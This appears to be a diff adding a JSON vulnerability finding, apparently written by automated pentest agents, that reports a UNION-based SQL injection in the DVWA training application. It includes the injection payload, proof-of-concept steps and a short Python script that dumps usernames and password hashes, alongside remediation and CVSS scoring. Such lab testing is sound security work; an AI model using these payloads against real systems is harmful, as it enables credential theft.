@@ -1,0 +1,52 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection allows extraction of users credentials on DVWA",
+    "severity": "high",
+    "timestamp": "2026-12-10 00:55:33 UTC",
+    "description": "The `id` parameter on the SQL Injection page is vulnerable to UNION-based injection, exposing usernames and passwords from the `users` table.",
+    "impact": "An unauthenticated attacker can retrieve all usernames and password hashes from the DVWA database.",
+    "target": "http://host.docker.internal:4280/vulnerabilities/sqli/",
+    "technical_analysis": "The page builds the query `SELECT first_name, last_name FROM users WHERE user_id = $id` without proper sanitisation. Supplying `1 UNION SELECT user, password FROM users-- ` concatenates a second SELECT that returns the `user` and `password` columns from the `users` table, which are then rendered in the response.",
+    "poc_description": "1. Log in to DVWA.\n2. Navigate to the SQL Injection page.\n3. Enter the payload `1 UNION SELECT user, password FROM users-- ` into the ID field.\n4. Click Submit.\n5. The response lists all usernames and password hashes.",
+    "poc_script_code": "import requests\nurl = 'http://host.docker.internal:4280/vulnerabilities/sqli/'\nparams = {'id': '1 UNION SELECT user, password FROM users-- ', 'Submit': 'Submit'}\nresp = requests.get(url, params=params, cookies={'security':'low', 'PHPSESSID':'93c2d6286d292b751b69f3a58dd420f8'})\nprint(resp.text)",
+    "remediation_steps": "Use prepared statements with parameterised queries for the `id` value. Validate that the input is numeric before using it in the SQL query.",
+    "evidence": "Raw HTTP response:\n```\nHTTP/1.1 200 OK\nServer: nginx/1.30.6\nDate: Thu, 10 Dec 2026 00:55:13 GMT\nContent-Type: text/html;charset=utf-8\nContent-Length: 4698\nConnection: keep-alive\nX-Powered-By: PHP/8.5.11\nExpires: Tue, 23 Jun 2009 12:00:00 GMT\nCache-Control: no-cache, must-revalidate\nPragma: no-cache\nVary: Accept-Encoding\n\n<!DOCTYPE html>... (truncated)\n```",
+    "assumptions": "DVWA is running with security level set to Low, allowing unsanitised input to be concatenated into the query.",
+    "counterevidence": "No input validation or prepared statements are present; the page directly concatenates the `id` parameter into the SQL query.",
+    "confidence": "high",
+    "severity_change_conditions": "If the security level were increased to Medium or High, the application would sanitize the input, reducing the impact to none.",
+    "fix_effort": "low",
+    "cvss": 7.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "N",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "http_exchange_ids": [
+      "27"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "09f79db0",
+    "agent_name": "DVWA SQLi Exploit Agent",
+    "update_history": [
+      {
+        "timestamp": "2026-12-10 00:55:58 UTC",
+        "fields": [
+          "evidence"
+        ],
+        "reason": "Add raw HTTP response evidence",
+        "agent_id": "a5c0137c",
+        "agent_name": "Root Agent"
+      }
+    ],
+    "updated_at": "2026-12-10 00:55:58 UTC"
+  }
+]
